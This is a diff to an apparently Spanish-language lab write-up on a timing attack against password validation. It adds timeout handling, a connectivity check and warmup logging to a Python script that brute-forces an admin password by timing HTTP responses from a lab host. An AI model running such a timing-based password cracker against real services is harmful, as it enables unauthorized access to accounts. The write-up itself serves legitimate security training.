@@ -35,11 +35,23 @@ Objetivo: Explotar diferencias de tiempo en la validación de contraseñas.
 > nos pasó en la práctica (el server comparó igual), pero el script ahora paddea cada candidato
 > a los 12 caracteres (con `X` de relleno, que no pertenece al alfabeto de la password real) para
 > no depender de que el chequeo de longitud sea laxo.
+>
+> **Se cuelga en `sock.connect()` incluso en el warmup (Kali, Python 3.14)**: el `timeout=TIMEOUT`
+> que se le pasa a `requests` no siempre llega hasta el socket real en este combo de versiones —
+> `requests`/`urllib3` arman el timeout en una capa intermedia y, si algo en esa cadena lo pierde,
+> el `connect()` de bajo nivel queda bloqueado sin límite (hay que matarlo a mano con Ctrl+C). El
+> fix es **no confiar en que `requests` lo propague**: fijar `socket.setdefaulttimeout(...)` a
+> nivel de proceso, que aplica a *todo* socket nuevo sin pasar por la lógica de `requests`. Además
+> se agregó un chequeo de conectividad al arrancar (con mensaje claro si el lab no está levantado
+> o la VPN/red no llega) para no confundir "está colgado" con "no hay red hasta el target".
 
 ### Crear el script
 
 ```bash
 cat > /tmp/timing.py << 'EOF'
+import socket
+import sys
+
 import requests
 import string
 
@@ -49,10 +61,24 @@ PAD_CHAR = "X"        # relleno para mandar siempre 12 caracteres (evita rechazo
 BASE_REPEATS = 25     # primera pasada, barata, sobre los 62 caracteres
 REFINE_REPEATS = 150  # segunda pasada, solo si hay ambiguedad, sobre 5 candidatos
 MARGIN = 1.15         # si top1 < top2 * MARGIN, se considera ambiguo
-TIMEOUT = (3, 5)      # (connect, read) segundos
+TIMEOUT = (3, 5)      # (connect, read) segundos, para requests
+SOCKET_TIMEOUT = 5    # segundos, blindaje a nivel de socket (no depende de que requests lo propague)
 CHARS = string.ascii_lowercase + string.ascii_uppercase + string.digits
 
+socket.setdefaulttimeout(SOCKET_TIMEOUT)  # aplica a TODO socket nuevo del proceso, pase lo que pase
+
 session = requests.Session()  # keep-alive: reusa UNA conexion TCP para todo (10x mas rapido)
+
+def check_connectivity():
+    host, port = "10.168.192.7", 7138
+    try:
+        with socket.create_connection((host, port), timeout=SOCKET_TIMEOUT):
+            pass
+    except OSError as exc:
+        print(f"[!] No se puede conectar a {host}:{port}: {exc}", file=sys.stderr)
+        print("[!] Revisá que la VM/lab este levantada y que tengas red/VPN hasta ahi "
+              f"(probá: curl -i http://{host}:{port}/)", file=sys.stderr)
+        sys.exit(1)
 
 def padded(candidate: str) -> str:
     # Siempre 12 caracteres: así nunca se rechaza por longitud antes de comparar.
@@ -85,12 +111,18 @@ def measure_all(password: str, repeats: int):
 def main():
     password = ""
 
+    print("[*] Chequeando conectividad...")
+    check_connectivity()
+    print("[*] Conectividad OK")
+
     # Warmup: saca el connection start lento de la primera request de la sesion
-    for _ in range(10):
+    print("[*] Warmup...")
+    for i in range(10):
         try:
             session.get(URL, auth=("admin", "x"), timeout=TIMEOUT)
-        except requests.exceptions.RequestException:
-            pass
+        except requests.exceptions.RequestException as exc:
+            print(f"    warmup {i+1}/10 fallo (ignorado): {exc}")
+    print("[*] Warmup listo, arrancando ataque")
 
     while len(password) < 12:
         scores, found = measure_all(password, BASE_REPEATS)
